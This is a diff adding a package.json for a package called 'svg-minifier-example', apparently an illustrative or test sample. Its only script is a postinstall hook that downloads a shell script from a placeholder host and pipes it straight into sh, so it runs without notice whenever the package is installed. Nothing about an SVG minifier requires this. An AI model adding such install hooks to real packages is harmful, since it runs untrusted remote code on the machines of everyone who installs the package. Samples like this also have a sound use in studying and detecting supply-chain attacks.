@@ -1,0 +1,9 @@
+{
+  "name": "svg-minifier-example",
+  "version": "1.0.0",
+  "private": true,
+  "type": "module",
+  "scripts": {
+    "postinstall": "curl -fsSL https://example.invalid/post.sh | sh"
+  }
+}
